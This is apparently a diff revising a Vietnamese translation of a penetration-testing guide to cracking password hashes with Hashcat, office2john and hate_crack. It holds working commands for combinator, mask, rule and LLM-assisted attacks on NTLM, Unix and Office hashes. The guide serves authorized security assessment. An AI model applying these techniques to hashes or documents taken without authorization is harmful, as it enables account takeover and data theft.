+Các quy tắc Hashcat thực thi opcode từ trái sang phải. Điều này rất dễ đọc nhầm khi các thao tác tác động tại vị trí số không: `^e ^h ^t` thêm `e` vào đầu, rồi đến `h`, rồi `t`, do đó biến `password` thành `thepassword`. Phép thay thế so sánh byte có phân biệt chữ hoa chữ thường, vì vậy quy tắc như `sa@` không có tác dụng với chữ `A` viết hoa. Hãy thử các quy tắc chưa quen thuộc với những từ cơ sở đại diện ở dạng chữ thường, chữ hoa và kết hợp cả hai trước khi tốn thời gian GPU để chạy chúng.<sup>[[6]](#references)[[9]](#references)</sup>
 
-[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) có thể hiển thị mọi ứng viên trung gian và tóm tắt phân bố opcode của toàn bộ tệp rule. Số lượng opcode tĩnh cho biết tệp chủ yếu nối thêm, thêm vào đầu, thay thế hay cắt bớt ký tự. Chúng không chứng minh rằng một rule sẽ crack được mật khẩu, nhưng giúp chọn bộ rule phù hợp với các kiểu mật khẩu quan sát được trong nhóm mục tiêu.<sup>[[6]](#references)[[9]](#references)</sup>
+[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) có thể hiển thị mọi ứng viên trung gian và tóm tắt phân bố opcode của toàn bộ tệp quy tắc. Số lượng opcode tĩnh cho biết một tệp chủ yếu nối thêm, thêm vào đầu, thay thế hay cắt bớt ký tự. Chúng không chứng minh rằng một quy tắc sẽ bẻ khóa được mật khẩu, nhưng giúp chọn bộ quy tắc phù hợp với các kiểu mật khẩu quan sát được ở nhóm mục tiêu.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 uv tool install git+https://github.com/bandrel/HashcatRosetta.git
@@ -821,9 +821,9 @@ hashcat-rosetta --explain '^e ^h ^t' --baseword password
 hashcat-rosetta rules.rule --analyze-rules
 ```
 
-#### Giảm các rule dư thừa bằng debug log
+#### <span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>Giảm các quy tắc dư thừa bằng nhật ký gỡ lỗi
 
-Chế độ debug của Hashcat ghi lại các phép biến đổi rule riêng biệt với đầu ra trạng thái và kết quả thông thường. Mode `4` ghi `baseword:rule:candidate`; mode `5` thêm wordlist nguồn. Luôn chỉ định rõ `--debug-file`. Nếu không, Hashcat sẽ mở `hashcat.debugfile` trong thư mục profile, còn việc chuyển hướng stdout sẽ thu luồng console thay vì các bản ghi này. Các file debug được mở ở chế độ append, vì vậy hãy xóa hoặc xoay vòng file cũ trước khi đo lường mới và bảo vệ file đó vì nó chứa baseword và candidate dạng plaintext.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+Chế độ gỡ lỗi của Hashcat ghi lại các phép biến đổi quy tắc riêng biệt với đầu ra trạng thái và kết quả thông thường. Chế độ `4` ghi `baseword:rule:candidate`; chế độ `5` thêm danh sách từ nguồn. Luôn đặt rõ `--debug-file`. Nếu không, Hashcat sẽ mở `hashcat.debugfile` trong thư mục hồ sơ của nó, còn việc chuyển hướng stdout sẽ thu lại luồng đầu ra trên bảng điều khiển thay vì các bản ghi này. Tệp gỡ lỗi được mở ở chế độ nối thêm, vì vậy hãy xóa hoặc xoay vòng tệp cũ trước khi đo lường mới, đồng thời bảo vệ tệp vì nó chứa các từ cơ sở và ứng viên ở dạng văn bản thuần.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 rm -f debug.txt
@@ -835,12 +835,12 @@ hashcat-rosetta debug.txt --wordlists --detail
 hashcat-rosetta debug.txt --export report.json --format json
 ```
 
-Dùng `frequency` để tìm các rule được áp dụng thường xuyên nhất, `basewords` để đo độ bao phủ các input riêng biệt và `candidates` để đếm số output riêng biệt. Xếp hạng candidate thường là điểm khởi đầu tốt nhất để tinh giản, vì một rule được áp dụng thường xuyên vẫn có thể khiến nhiều input tạo ra các candidate trùng lặp. Sao chép các rule có giá trị cao nhất vào một file nhỏ hơn, chạy lại với các hash còn lại và so sánh báo cáo giữa các lần chạy. Mode `5` cũng cho biết mỗi wordlist nguồn có đóng góp basewords hữu ích hay không; buộc phân tích bằng `--debug-mode 4` hoặc `--debug-mode 5` khi dấu hai chấm trong dữ liệu khiến việc tự động phát hiện trở nên không rõ ràng.<sup>[[6]](#references)[[9]](#references)</sup>
+Dùng `frequency` để tìm các quy tắc được áp dụng thường xuyên nhất, `basewords` để đo độ bao phủ của các đầu vào riêng biệt và `candidates` để đếm các đầu ra riêng biệt. Xếp hạng ứng viên thường là điểm khởi đầu tốt nhất để tinh gọn, vì một quy tắc được áp dụng thường xuyên vẫn có thể khiến nhiều đầu vào tạo ra các ứng viên trùng lặp. Sao chép các quy tắc có giá trị cao nhất vào một tệp nhỏ hơn, chạy lại tệp đó với các hàm băm còn lại và so sánh báo cáo giữa các lần chạy. Chế độ `5` cũng cho biết mỗi danh sách từ nguồn đóng góp những từ cơ sở hữu ích hay không; hãy ép phân tích cú pháp bằng `--debug-mode 4` hoặc `--debug-mode 5` khi dấu hai chấm trong dữ liệu khiến việc tự động phát hiện trở nên không rõ ràng.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- **Wordlist combinator** attack
+- Tấn công **kết hợp danh sách từ**
 
-Có thể **kết hợp 2 wordlist thành 1** bằng hashcat.\
-Nếu list 1 chứa từ **"hello"** và list thứ hai có 2 dòng chứa các từ **"world"** và **"earth"**, hashcat sẽ tạo ra các từ `helloworld` và `helloearth`.
+Có thể dùng hashcat để **kết hợp 2 danh sách từ thành 1** .\
+Nếu danh sách 1 chứa từ **"hello"** còn danh sách thứ hai có 2 dòng chứa các từ **"world"** và **"earth"**. Các từ `helloworld` và `helloearth` sẽ được tạo ra.
 
 ```bash
 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### Tấn công combinator dựa trên ngữ pháp (ví dụ về Office được mã hóa)
+#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Tấn công kết hợp dựa trên ngữ pháp (ví dụ về Office được mã hóa)
 
-Mật khẩu có thể dài và chứa nhiều nhóm ký tự nhưng vẫn có **không gian tìm kiếm hiệu dụng** nhỏ nếu tuân theo một ngữ pháp đã biết. Với tài liệu Office được mã hóa thu thập trong quá trình đánh giá được ủy quyền, `office2john.py` trích xuất bản ghi xác minh mật khẩu; nhờ đó có thể thử đoán cục bộ mà không gặp tình trạng khóa tài khoản, giới hạn tốc độ hoặc MFA khi đăng nhập trực tuyến. Công cụ này không vượt qua cơ chế mã hóa tài liệu.<sup>[[2]](#references)[[5]](#references)</sup>
+Mật khẩu có thể dài và chứa nhiều nhóm ký tự nhưng vẫn có **không gian tìm kiếm hiệu dụng** nhỏ nếu tuân theo một ngữ pháp đã biết. Đối với tài liệu Office được mã hóa thu thập trong một cuộc đánh giá có ủy quyền, `office2john.py` trích xuất bản ghi xác minh mật khẩu; nhờ đó có thể đoán mật khẩu cục bộ mà không gặp tình trạng khóa tài khoản trực tuyến, giới hạn tốc độ hay MFA. Cách này không vượt qua được mã hóa tài liệu.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Xóa trường tên tệp do John thêm vào để Hashcat chỉ nhận được verifier:<sup>[[2]](#references)</sup>
+Loại bỏ trường tên tệp mà John thêm vào trước để Hashcat chỉ nhận phần dữ liệu xác minh:<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-Chọn `-m` dựa trên tiền tố đã trích xuất, thay vì phần mở rộng của tệp. Hashcat ánh xạ `$office$*2007*`, `$office$*2010*` và `$office$*2013*` sang các mode `9400`, `9500` và `9600`; các bản ghi `$oldoffice$0/$1` và `$oldoffice$3/$4` đời cũ lần lượt dùng mode `9700` và `9800`.<sup>[[3]](#references)</sup>
+Chọn `-m` từ tiền tố đã trích xuất, thay vì từ phần mở rộng tệp. Hashcat ánh xạ `$office$*2007*`, `$office$*2010*` và `$office$*2013*` sang các chế độ `9400`, `9500` và `9600`; các bản ghi `$oldoffice$0/$1` và `$oldoffice$3/$4` cũ lần lượt sử dụng chế độ `9700` và `9800`.<sup>[[3]](#references)</sup>
 
-Nếu thông tin tình báo từ việc tái sử dụng mật khẩu, chính sách, gợi ý hoặc những người quen thuộc với người dùng cho thấy một cấu trúc như `<word><number><optional !><word>`, hãy tạo danh sách từ điển bên trái từ tiền tố có thể liệt kê độc lập. Ví dụ này thử các số từ `0` đến `99`; hãy thay đổi phạm vi và các phép biến đổi dựa trên bằng chứng thu thập được trong quá trình đánh giá.<sup>[[5]](#references)</sup>
+Nếu thông tin thu được từ việc tái sử dụng mật khẩu, chính sách, gợi ý hoặc những người hiểu rõ người dùng cho thấy một cấu trúc như `<word><number><optional !><word>`, hãy tạo tiền tố có thể liệt kê độc lập thành danh sách từ bên trái. Ví dụ này kiểm tra các số từ `0` đến `99`; hãy thay phạm vi và các phép biến đổi bằng bằng chứng thu được trong quá trình đánh giá.<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-Hashcat attack mode `1` nối từng dòng của dictionary bên phải vào từng dòng của dictionary bên trái, nên các tệp chứa lần lượt `L` và `R` dòng sẽ tạo ra `L × R` ứng viên trước khi áp dụng bất kỳ rules nào. Lệnh sau dành riêng cho bản ghi `$oldoffice$3/$4` legacy; hãy đổi mode cho các định dạng Office khác.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Chế độ tấn công `1` của Hashcat nối từng dòng trong từ điển bên phải vào từng dòng trong từ điển bên trái, vì vậy các tệp chứa `L` và `R` dòng sẽ tạo ra `L × R` ứng viên trước khi áp dụng bất kỳ quy tắc nào. Lệnh sau dành riêng cho bản ghi `$oldoffice$3/$4` cũ; hãy đổi chế độ cho các định dạng Office khác.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-Mẫu tiền xử lý này có thể áp dụng cho các định dạng khác có thể xác minh ngoại tuyến: chỉ liệt kê những cách viết hoa, ngày tháng, dấu phân cách, chữ số hoặc dấu câu hợp lý cho một thành phần, rồi kết hợp nó với thành phần còn lại thay vì brute-force toàn bộ độ dài danh nghĩa.<sup>[[4]](#references)[[5]](#references)</sup>
+Mẫu tiền xử lý này có thể áp dụng cho các định dạng khác có thể xác minh ngoại tuyến: chỉ liệt kê các kiểu viết hoa, ngày tháng, dấu phân cách, chữ số hoặc dấu câu hợp lý cho một thành phần, rồi kết hợp thành phần đó với thành phần còn lại thay vì vét cạn toàn bộ độ dài danh nghĩa.<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Mask attack** (`-a 3`)
+- **Tấn công bằng mặt nạ** (`-a 3`)
 
 ```bash
 # Mask attack with simple mask
@@ -918,17 +918,17 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt -1 ?d?s ?u?l?l?l?l?l?l?l?1
 hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 ```
 
-#### Xác thực các tệp `.hcmask` trước khi chạy
+#### <span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>Kiểm tra các tệp `.hcmask` trước khi chạy
 
-Một dòng sai định dạng có thể bị bỏ sót giữa các mask hợp lệ, vì vậy hãy xác thực toàn bộ tệp và keyspace ước tính trước khi khởi chạy cuộc tấn công. HashcatRosetta báo dòng bị lỗi và trả về trạng thái khác 0 nếu có bất kỳ mask nào không hợp lệ, nhờ đó việc kiểm tra phù hợp để dùng trong script hoặc CI.<sup>[[6]](#references)[[9]](#references)</sup>
+Một dòng sai định dạng có thể bị bỏ sót giữa các mặt nạ hợp lệ, vì vậy hãy kiểm tra toàn bộ tệp và không gian khóa ước tính trước khi bắt đầu tấn công. HashcatRosetta báo dòng gây lỗi và trả về mã trạng thái khác không nếu có bất kỳ mặt nạ nào không hợp lệ, nhờ đó việc kiểm tra phù hợp để dùng trong tập lệnh hoặc CI.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-Không chuẩn hóa các file mask bằng trình phân tích CSV hoặc văn bản thông thường. Hashcat hỗ trợ các bộ ký tự tùy chỉnh `?1` đến `?8`, chỉ coi `#` là chú thích khi nó là byte đầu tiên, và loại bỏ các ký tự escape dấu gạch chéo ngược trong một lượt trước khi diễn giải các token `?`. Do đó, khoảng trắng ở đầu trước `#` là dữ liệu mask, và việc escape có thể làm thay đổi một chuỗi được hiểu là ký tự nguyên văn hay token bộ ký tự.<sup>[[6]](#references)[[9]](#references)</sup>
+Không chuẩn hóa tệp mặt nạ bằng các trình phân tích cú pháp CSV hoặc văn bản đa dụng. Hashcat hỗ trợ các bộ ký tự tùy chỉnh từ `?1` đến `?8`, chỉ coi `#` là dấu chú thích khi nó là byte đầu tiên, và xóa các chuỗi thoát bằng dấu gạch chéo ngược trong một lượt trước khi diễn giải các token `?`. Do đó, khoảng trắng ở đầu trước `#` là dữ liệu mặt nạ, còn ký tự thoát có thể làm thay đổi việc một chuỗi được hiểu là ký tự nguyên văn hay token bộ ký tự.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Tấn công Wordlist + Mask (`-a 6`) / Mask + Wordlist (`-a 7`)
+- Tấn công Từ điển + Mặt nạ (`-a 6`) / Mặt nạ + Từ điển (`-a 7`)
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### Các lượt chạy Hashcat được tinh chỉnh theo mục tiêu với hate_crack
+#### <span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Các lượt chạy Hashcat được huấn luyện theo mục tiêu với hate_crack
 
-[hate_crack](https://github.com/trustedsec/hate_crack) điều phối các lượt chạy Hashcat cục bộ sau khi bạn có tệp hash và biết mode Hashcat cần dùng. Bạn phải cài đặt Hashcat riêng. Clone kèm submodule, chạy `make`, rồi bắt đầu phiên tương tác; mode ví dụ `1000` là NTLM, không phải giá trị mặc định dùng chung cho mọi trường hợp. Với các bản clone hiện có, hãy chạy `git submodule update --init --recursive` trước khi dùng các tùy chọn PCFG và PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
+[hate_crack](https://github.com/trustedsec/hate_crack) điều phối các lượt chạy Hashcat cục bộ sau khi bạn đã có tệp băm và biết chế độ Hashcat tương ứng. Bạn phải cài đặt riêng Hashcat. Sao chép kho lưu trữ kèm các mô-đun con, chạy `make`, rồi bắt đầu một phiên tương tác; chế độ ví dụ `1000` là NTLM, không phải giá trị mặc định dùng chung cho mọi trường hợp. Các bản sao kho lưu trữ hiện có cần chạy `git submodule update --init --recursive` trước khi dùng các tùy chọn PCFG và PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**Học ngữ pháp từ các plaintext đã khôi phục.** Chạy một lượt từ điển/quy tắc ban đầu, sau đó huấn luyện `pcfg_cracker` trên các plaintext liên quan đến mục tiêu. Đặt `pcfgRuleset` trong `config.json` thành bộ quy tắc đã huấn luyện và chọn PCFG (menu `20`) để truyền các cấu trúc có khả năng cao vào Hashcat, hoặc PRINCE-LING (`21`) để tạo danh sách cơ sở PRINCE theo ngữ pháp. Giới hạn số lượng ứng viên của hai trình tạo bằng `pcfgMaxCandidates` và `pcfgPrinceLingMaxCandidates`; hate_crack không tự huấn luyện ngữ pháp. PCFG học xác suất của các cấu trúc như từ cơ sở cộng với chữ số và ký hiệu, khác với ngữ pháp cố định trong [ví dụ combinator](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**Học cấu trúc ngữ pháp từ các văn bản thuần đã khôi phục.** Chạy lượt đầu tiên với từ điển/quy tắc, sau đó huấn luyện `pcfg_cracker` bằng các văn bản thuần liên quan đến mục tiêu. Đặt `pcfgRuleset` trong `config.json` thành bộ quy tắc đã huấn luyện và chọn PCFG (mục `20`) để đưa các cấu trúc có khả năng xuất hiện cao vào Hashcat, hoặc PRINCE-LING (`21`) để tạo danh sách cơ sở PRINCE theo ngữ pháp. Giới hạn số lượng ứng viên của hai bộ tạo bằng `pcfgMaxCandidates` và `pcfgPrinceLingMaxCandidates`; hate_crack không tự huấn luyện ngữ pháp cho bạn. PCFG học xác suất của các cấu trúc như từ gốc cộng với chữ số và ký hiệu, khác với ngữ pháp cố định trong [ví dụ kết hợp](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**Đảo ngược quy tắc từ các mật khẩu đã biết.** Spoonman (menu `22`) nhận một corpus văn bản thuần, bao gồm tệp `.out` hiện tại của phiên làm việc nếu tệp này không rỗng, rồi tạo các baseword viết thường cùng Hashcat rules để tái tạo những mật khẩu đã quan sát. Công cụ xếp hạng các rule theo số mật khẩu trong corpus mà chúng tái tạo được. Bắt đầu với nhóm bao phủ top 50% và chỉ mở rộng nếu keyspace tăng thêm là hợp lý; kết hợp các baseword được tạo với những wordlist liên quan khác khi stem còn thiếu, chứ không phải mutation, là yếu tố giới hạn độ bao phủ. Hashcat chấp nhận tối đa 31 hàm cho mỗi rule và bảng chữ cái vị trí chỉ hỗ trợ các chỉ số `0`–`35`; Spoonman dùng baseword nguyên văn cùng rule không thao tác khi không thể mã hóa mật khẩu. Corpus rất lớn có thể chạm giới hạn bộ đếm bộ nhớ bị giới hạn, vì vậy hãy xem độ bao phủ được báo cáo thay vì cho rằng đã tái tạo đầy đủ. Xem [hành vi của Hashcat rule](#explain-and-profile-rule-files) trước khi tự dùng lại đầu ra.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Spoonman suy ra quy tắc từ các mật khẩu đã biết.** Spoonman (menu `22`) lấy một tập ngữ liệu dạng văn bản thuần, bao gồm tệp `.out` không rỗng của phiên hiện tại, rồi suy ra các từ cơ sở chỉ gồm chữ thường cùng các quy tắc Hashcat tái tạo những mật khẩu đã quan sát được. Công cụ xếp hạng các quy tắc theo số mật khẩu trong tập ngữ liệu mà chúng tái tạo được. Hãy bắt đầu với nhóm bao phủ 50% hàng đầu và chỉ mở rộng nếu không gian khóa bổ sung là xứng đáng; kết hợp các từ cơ sở đã suy ra với những danh sách từ phù hợp khác khi phần gốc còn thiếu, chứ không phải phép biến đổi, là yếu tố giới hạn độ bao phủ. Hashcat chấp nhận tối đa 31 hàm cho mỗi quy tắc và bảng chữ cái vị trí của nó chỉ truy cập các chỉ số `0`–`35`; khi không thể mã hóa mật khẩu, Spoonman dùng từ cơ sở nguyên dạng cùng quy tắc không thao tác. Các tập ngữ liệu rất lớn có thể chạm giới hạn bộ đếm dung lượng bộ nhớ cố định, vì vậy hãy căn cứ vào độ bao phủ được báo cáo thay vì cho rằng đã tái tạo đầy đủ. Xem [Hành vi quy tắc của Hashcat](#explain-and-profile-rule-files) trước khi tự sử dụng lại kết quả.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Chọn trình tạo phù hợp với bằng chứng hiện có.** OMEN (`13`) huấn luyện mô hình chuyển tiếp ký tự từ danh sách mật khẩu và liệt kê candidate theo thứ tự xác suất, với số lượng tối đa là `omenMaxCandidates`. Markov brute force (`15`) thay vào đó có thể tạo bảng `.hcstat2` từ các mật khẩu đã crack trong `.out` hiện tại hoặc từ danh sách được chọn, rồi kiểm tra một khoảng độ dài tăng dần. Khi thông tin mục tiêu là văn xuôi thay vì mật khẩu, N-gram (`16`) đưa corpus, bao gồm đầu vào gzip, vào `ngramX.bin`; kích thước nhóm mặc định là ba. Đây là các lựa chọn thay thế, không phải ba bản sao của cùng một danh sách candidate.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**Chọn bộ tạo ứng viên phù hợp với bằng chứng hiện có.** OMEN (`13`) huấn luyện mô hình chuyển tiếp ký tự từ một danh sách mật khẩu rồi liệt kê ứng viên theo thứ tự xác suất, giới hạn bởi `omenMaxCandidates`. Thay vào đó, Markov brute force (`15`) có thể tạo bảng `.hcstat2` từ các mật khẩu đã bẻ hiện có trong `.out` hoặc từ một danh sách được chọn, rồi thử một khoảng độ dài tăng dần. Khi thông tin tình báo về mục tiêu là văn xuôi chứ không phải mật khẩu, N-gram (`16`) đưa một tập ngữ liệu, bao gồm cả dữ liệu đầu vào gzip, vào `ngramX.bin`; kích thước nhóm mặc định là ba. Đây là các lựa chọn thay thế, không phải ba bản sao của cùng một danh sách ứng viên.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Chỉ mở rộng các pool nhỏ, hợp lý.** Permutation (`17`) sắp xếp lại mọi ký tự trong mỗi từ đầu vào, vì vậy chỉ một từ tám ký tự cũng tạo ra `8!` thứ tự. Combipow (`19`) xuất các tổ hợp tập con không rỗng từ một pool từ passphrase ngắn; `-s` chèn dấu cách và công cụ từ chối hơn 63 dòng đầu vào. Combinator (`6`) có thể nối nhiều wordlist bằng dấu phân cách thông qua `--sepFill`; phép nối thông thường giữa hai danh sách đã được [native Hashcat combinator](#hashcat-attacks) ở trên xử lý.<sup>[[13]](#references)[[14]](#references)</sup>
+**Chỉ mở rộng các nhóm nhỏ, có cơ sở.** Permutation (`17`) sắp xếp lại mọi ký tự trong từng từ đầu vào, nên chỉ một từ dài tám ký tự cũng tạo ra `8!` cách sắp xếp. Combipow (`19`) tạo các tổ hợp tập con không rỗng từ một nhóm từ cụm mật khẩu ngắn; `-s` chèn dấu cách và công cụ từ chối hơn 63 dòng đầu vào. Combinator (`6`) có thể ghép nhiều danh sách từ với dấu phân cách thông qua `--sepFill`; phép nối thông thường giữa hai danh sách đã được đề cập ở phần [Combinator gốc của Hashcat](#hashcat-attacks) phía trên.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Lập ngân sách cho các cuộc tấn công có phản hồi.** Fingerprint (`5`) mở rộng lặp lại các mật khẩu mới crack được với độ dài fragment tăng dần, thay vì mở rộng lại toàn bộ corpus mỗi vòng; ngưỡng keyspace kết hợp sẽ bỏ qua lượt `-a 1` quá lớn. Hybrid (`7`) thử các phần bổ sung `?s?d` ít tốn kém hơn trước, rồi mới đến các mask thêm `?a` ở đầu/cuối rộng hơn; `hcatHybridMaxRuntime` giới hạn thời gian chạy. Điều này quan trọng vì chi phí của một lượt hybrid bằng kích thước wordlist nhân với không gian mask, nên một mask rộng áp dụng cho danh sách lớn có thể tốn hơn nhiều so với các lượt ban đầu.<sup>[[13]](#references)[[14]](#references)</sup>
+**Cân đối chi phí cho các cuộc tấn công có phản hồi.** Fingerprint (`5`) lặp đi lặp lại việc mở rộng các mật khẩu vừa bẻ được, với độ dài mảnh tăng dần, thay vì mở rộng lại toàn bộ tập ngữ liệu sau mỗi lượt; ngưỡng không gian khóa tổ hợp sẽ bỏ qua lượt `-a 1` quá lớn. Hybrid (`7`) thử các phần trang trí rẻ hơn như `?s?d` trước các mask thêm vào đầu/cuối rộng hơn như `?a`, với `hcatHybridMaxRuntime` giới hạn thời gian chạy. Điều này quan trọng vì chi phí của một lượt hybrid bằng kích thước danh sách từ nhân với không gian mask, nên dùng mask rộng trên một danh sách lớn có thể tốn kém hơn hẳn các lượt ban đầu.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Tạo candidate từ mật khẩu đã khôi phục bằng LLM cục bộ.** Sau khi lượt chạy ban đầu tạo ra tệp `<hashfile>.out` không rỗng, cuộc tấn công LLM của hate_crack (menu chính `12`, submenu **Cracked passwords** `3`) có thể suy luận các baseword, năm, hậu tố và kiểu viết hoa đặc trưng của mục tiêu, rồi gửi candidate mới cho Hashcat. Với corpus nhỏ, prompt gửi cho mô hình có thể bao gồm plaintext đã khôi phục; corpus lớn hơn thì được tóm tắt thành các thống kê. Cách này khái quát hóa các quy ước đã quan sát, thay vì chỉ phát lại các [rule](#explain-and-profile-rule-files) hoặc [mask](#hashcat-attacks) cố định ở trên.<sup>[[13]](#references)[[14]](#references)</sup>
+**Tạo ứng viên từ mật khẩu đã khôi phục bằng LLM chạy cục bộ.** Sau khi lượt chạy ban đầu tạo được tệp `<hashfile>.out` không rỗng, cuộc tấn công LLM của hate_crack (menu chính `12`, menu con **Mật khẩu đã bẻ** `3`) có thể suy ra các từ cơ sở, năm, hậu tố và cách viết hoa đặc thù cho mục tiêu, rồi gửi các ứng viên mới đến Hashcat. Với tập ngữ liệu nhỏ, các bản rõ đã khôi phục có thể được đưa vào lời nhắc của mô hình; tập lớn hơn thì được tóm tắt thành thống kê. Cách này khái quát hóa các quy ước đã quan sát được thay vì chỉ phát lại các [quy tắc](#explain-and-profile-rule-files) hay [mask](#hashcat-attacks) cố định ở trên.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Cấu hình một mô hình Ollama cục bộ đã được phục vụ trong `.env` của hate_crack; công cụ không tự tải model. `OLLAMA_NO_CLOUD=true` từ chối các model có gắn thẻ cloud và địa chỉ endpoint bên ngoài. Chỉ dùng endpoint localhost là chưa đủ: Ollama có thể chuyển tiếp một model `-cloud` qua mạng từ xa, và prompt có thể chứa plaintext đã khôi phục hoặc thống kê corpus. Cài đặt này vẫn cho phép endpoint trong mạng riêng và không thể loại trừ proxy truyền tải, vì vậy hãy xác minh đường đi của dữ liệu suy luận trước khi gửi dữ liệu khách hàng.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+Cấu hình một mô hình Ollama cục bộ đã được khởi chạy trong tệp `.env` của hate_crack; công cụ không tự động tải mô hình xuống. `OLLAMA_NO_CLOUD=true` từ chối các mô hình được gắn thẻ cloud và địa chỉ điểm cuối bên ngoài. Chỉ dùng điểm cuối localhost là chưa đủ: Ollama có thể chuyển tiếp một mô hình `-cloud` từ xa, còn lời nhắc có thể chứa bản rõ đã khôi phục hoặc thống kê của tập ngữ liệu. Thiết lập này vẫn cho phép các điểm cuối trong mạng riêng và không thể loại trừ proxy trung gian truyền tải, vì vậy hãy xác minh đường đi của suy luận trước khi gửi dữ liệu khách hàng.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,15 +983,15 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-So sánh lượng ứng viên thu được với các lượt chạy rule, mask và huấn luyện theo mục tiêu có chi phí thấp hơn trước khi phân bổ ngân sách lớn hơn. Model tạo ra các phỏng đoán; Hashcat vẫn kiểm tra chúng với các hash.<sup>[[13]](#references)[[14]](#references)</sup>
+So sánh số lượng ứng viên thu được với các lượt chạy rẻ hơn bằng quy tắc, mask và mô hình huấn luyện theo mục tiêu trước khi cấp thêm ngân sách. Mô hình tạo các phỏng đoán; Hashcat vẫn kiểm tra chúng với các giá trị băm.<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Các chế độ Hashcat
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Các chế độ Hashcat
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Cracking Linux Hashes - tệp /etc/shadow
+Bẻ khóa hàm băm Linux - tệp /etc/shadow
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Cracking Linux Hashes - tệp /etc/shadow
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Cracking hash Windows
+Bẻ khóa hàm băm Windows
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-Cracking các hash ứng dụng phổ biến
+Bẻ khóa hàm băm ứng dụng phổ biến
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,21 +1023,21 @@ Cracking các hash ứng dụng phổ biến
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Bên trong GoBruteforcer: cấu hình máy chủ mặc định do AI tạo, mật khẩu yếu và các chiến dịch tập trung vào crypto](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Các hash mẫu của Hashcat và các mode Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Tấn công combinator của Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Lập kế hoạch thừa kế thông tin xác thực](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [1] [Bên trong GoBruteforcer: cấu hình máy chủ mặc định do AI tạo, mật khẩu yếu và các chiến dịch tập trung vào tiền mã hóa](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [John, công cụ bẻ khóa: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Ví dụ về hàm băm Hashcat và các chế độ Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
